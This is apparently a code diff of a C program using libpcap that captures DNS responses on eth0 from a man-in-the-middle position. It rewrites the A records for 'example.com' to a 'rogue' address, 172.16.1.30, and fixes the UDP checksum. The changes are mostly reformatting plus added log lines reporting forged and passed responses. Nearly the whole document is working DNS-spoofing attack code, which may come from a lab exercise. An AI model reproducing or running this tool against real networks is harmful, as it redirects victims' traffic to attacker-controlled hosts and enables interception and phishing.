@@ -1,20 +1,20 @@
-#include <pcap.h>
-#include <stdio.h>
-#include <stdint.h>
-#include <string.h>
-#include <unistd.h>
 #include <arpa/inet.h>
-#include <sys/ioctl.h>
 #include <net/if.h>
 #include <net/if_arp.h>
 #include <netinet/ip.h>
 #include <netinet/udp.h>
+#include <pcap.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <string.h>
+#include <sys/ioctl.h>
+#include <unistd.h>
 
 #define ETH_HLEN 14
 #define ROGUE_IP "172.16.1.30"
-#define TARGET   "example.com"
+#define TARGET "example.com"
 
-static unsigned char *skip_name(unsigned char *p) {
+static unsigned char* skip_name(unsigned char* p) {
     while (*p != 0) {
         if ((*p & 0xc0) == 0xc0) return p + 2;
         p += (*p) + 1;
@@ -22,12 +22,12 @@ static unsigned char *skip_name(unsigned char *p) {
     return p + 1;
 }
 
-static void forge_example(unsigned char *frame) {
-    struct iphdr *ip = (struct iphdr *)(frame + ETH_HLEN);
+static void forge_example(unsigned char* frame) {
+    struct iphdr* ip = (struct iphdr*)(frame + ETH_HLEN);
     if (ip->protocol != IPPROTO_UDP) return;
     unsigned int ihl = ip->ihl * 4;
-    struct udphdr *udp = (struct udphdr *)(frame + ETH_HLEN + ihl);
-    unsigned char *dns = (unsigned char *)udp + 8;
+    struct udphdr* udp = (struct udphdr*)(frame + ETH_HLEN + ihl);
+    unsigned char* dns = (unsigned char*)udp + 8;
     if (ntohs(udp->len) < 8 + 12) return;
 
     if (!(dns[2] & 0x80)) return;
@@ -35,7 +35,7 @@ static void forge_example(unsigned char *frame) {
     unsigned int an = (dns[6] << 8) | dns[7];
     if (qd < 1 || an < 1) return;
 
-    unsigned char *p = dns + 12;
+    unsigned char* p = dns + 12;
     char name[256];
     int nl = 0;
     while (*p != 0) {
@@ -48,29 +48,33 @@ static void forge_example(unsigned char *frame) {
     if (nl > 0 && name[nl - 1] == '.') nl--;
     name[nl] = 0;
 
-    if (strcmp(name, TARGET) != 0) return;
+    if (strcmp(name, TARGET) != 0) {
+        printf("DNS response to %s, passing as it is\n", name);
+        return;
+    }
     unsigned int qtype = (p[0] << 8) | p[1];
     p += 4;
     if (qtype != 1) return;
 
+    printf("DNS response to %s, forging ip to %s\n", TARGET, ROGUE_IP);
     uint32_t rogue;
     inet_pton(AF_INET, ROGUE_IP, &rogue);
     for (unsigned int i = 0; i < an; i++) {
         p = skip_name(p);
         unsigned int type = (p[0] << 8) | p[1];
         unsigned int rdlen = (p[8] << 8) | p[9];
-        unsigned char *rdata = p + 10;
+        unsigned char* rdata = p + 10;
         if (type == 1 && rdlen == 4) memcpy(rdata, &rogue, 4);
         p = rdata + rdlen;
     }
 }
 
-static void add_cksum(unsigned char *frame) {
-    struct iphdr *ip = (struct iphdr *)(frame + ETH_HLEN);
+static void add_cksum(unsigned char* frame) {
+    struct iphdr* ip = (struct iphdr*)(frame + ETH_HLEN);
     if (ip->protocol != IPPROTO_UDP) return;
 
     unsigned int ihl = ip->ihl * 4;
-    struct udphdr *udp = (struct udphdr *)(frame + ETH_HLEN + ihl);
+    struct udphdr* udp = (struct udphdr*)(frame + ETH_HLEN + ihl);
     unsigned int ulen = ntohs(udp->len);
 
     udp->check = 0;
@@ -81,17 +85,20 @@ static void add_cksum(unsigned char *frame) {
     sum += htons(IPPROTO_UDP);
     sum += htons(ulen);
 
-    uint16_t *w = (uint16_t *)udp;
+    uint16_t* w = (uint16_t*)udp;
     unsigned int n = ulen;
-    while (n > 1) { sum += *w++; n -= 2; }
-    if (n == 1) sum += *(uint8_t *)w;
+    while (n > 1) {
+        sum += *w++;
+        n -= 2;
+    }
+    if (n == 1) sum += *(uint8_t*)w;
 
     while (sum >> 16) sum = (sum & 0xffff) + (sum >> 16);
     udp->check = (uint16_t)~sum;
     if (udp->check == 0) udp->check = 0xffff;
 }
 
-static int get_macs(const char *ifname, const char *ip,
+static int get_macs(const char* ifname, const char* ip,
                     unsigned char own_mac[6], unsigned char dst_mac[6]) {
     int fd = socket(AF_INET, SOCK_DGRAM, 0);
     if (fd < 0) return -1;
@@ -99,20 +106,23 @@ static int get_macs(const char *ifname, const char *ip,
     struct ifreq ifr;
     memset(&ifr, 0, sizeof ifr);
     strncpy(ifr.ifr_name, ifname, IFNAMSIZ - 1);
-    if (ioctl(fd, SIOCGIFHWADDR, &ifr) < 0) { close(fd); return -1; }
+    if (ioctl(fd, SIOCGIFHWADDR, &ifr) < 0) {
+        close(fd);
+        return -1;
+    }
     memcpy(own_mac, ifr.ifr_hwaddr.sa_data, 6);
 
     struct sockaddr_in dst;
     memset(&dst, 0, sizeof dst);
     dst.sin_family = AF_INET;
-    dst.sin_port   = htons(9);
+    dst.sin_port = htons(9);
     inet_pton(AF_INET, ip, &dst.sin_addr);
-    sendto(fd, "", 1, 0, (struct sockaddr *)&dst, sizeof dst);
+    sendto(fd, "", 1, 0, (struct sockaddr*)&dst, sizeof dst);
 
     for (int i = 0; i < 50; i++) {
         struct arpreq ar;
         memset(&ar, 0, sizeof ar);
-        struct sockaddr_in *pa = (struct sockaddr_in *)&ar.arp_pa;
+        struct sockaddr_in* pa = (struct sockaddr_in*)&ar.arp_pa;
         pa->sin_family = AF_INET;
         inet_pton(AF_INET, ip, &pa->sin_addr);
         strncpy(ar.arp_dev, ifname, sizeof ar.arp_dev - 1);
@@ -127,7 +137,7 @@ static int get_macs(const char *ifname, const char *ip,
     return -1;
 }
 
-int main(int argc, char **argv) {
+int main(int argc, char** argv) {
     int forge = (argc > 1 && strcmp(argv[1], "forge") == 0);
 
     unsigned char attacker_mac[6], resolver_mac[6];
@@ -137,8 +147,11 @@ int main(int argc, char **argv) {
     }
 
     char errbuf[PCAP_ERRBUF_SIZE];
-    pcap_t *h = pcap_open_live("eth0", 65535, 1, 10, errbuf);
-    if (!h) { fprintf(stderr, "open: %s\n", errbuf); return 1; }
+    pcap_t* h = pcap_open_live("eth0", 65535, 1, 10, errbuf);
+    if (!h) {
+        fprintf(stderr, "open: %s\n", errbuf);
+        return 1;
+    }
 
     struct bpf_program fp;
     if (pcap_compile(h, &fp, "udp port 53", 1, PCAP_NETMASK_UNKNOWN) ==
@@ -152,8 +165,8 @@ int main(int argc, char **argv) {
     }
 
     unsigned char buf[65535];
-    struct pcap_pkthdr *hdr;
-    const u_char *pkt;
+    struct pcap_pkthdr* hdr;
+    const u_char* pkt;
     while (pcap_next_ex(h, &hdr, &pkt) >= 0) {
         if (!pkt) continue;
         if (memcmp(pkt, attacker_mac, 6) != 0) continue;
